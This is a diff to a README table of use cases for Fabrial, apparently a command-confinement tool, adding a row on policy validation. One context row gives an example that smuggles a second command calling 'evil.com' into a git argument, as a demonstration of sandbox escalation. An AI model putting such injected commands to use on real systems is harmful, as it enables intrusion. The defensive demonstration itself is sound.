@@ -86,6 +86,7 @@ Every major use case for Fabrial is backed by dedicated, task-oriented recipes i
 | **Dynamic Tier Escalation & Fuzzing Confinement** | Automatically escalate ambiguous parameters, subshells, and differential fuzzing payloads to Tier 2 microVMs:<br/>`fabrial run -- git log -n 1 "; curl evil.com"` | [Guide](docs/use-cases/06-dynamic-tier-escalation.md) |
 | **Air-Gap Hermeticity Audit** | Empirically verify zero outbound DNS/TCP egress across installed local binaries under kernel-enforced `airlock run --airgap` confinement:<br/>`fabrial doctor --airgap --json` | [Guide](docs/use-cases/08-airgap-hermeticity-audit.md) |
 | **Local Multi-Agent Mission Control TUI (`fabrial-top`)** | Monitor $N=8$ parallel git worktrees, Fabrial sessions, Locksmith lease TTLs (zero Touch ID), Coppermind pending lens inbox, Tinmind traces & Oathgate checkpoints with `0.00ms` hot-path hop tax:<br/>`fabrial-top` / `fabrial top --snapshot --json` | [Guide](docs/use-cases/09-local-mission-control-tui.md) |
+| **Delegated Policy Validation (`EPVP v1`) & `PPMS v1` Manifests** | Validate opaque downstream `policies:` blocks in `fabrial.yaml` v2 out-of-band with 3-layer binary provenance, SHA-256 disk caching, and `0.00ms` hot-path `BONJOSKI_POLICY_<TOOL>` handoff:<br/>`fabrial policy validate --json` / `fabrial policy manifest` | [Guide](docs/use-cases/10-delegated-policy-validation-epvp.md) |
 
 ---
 
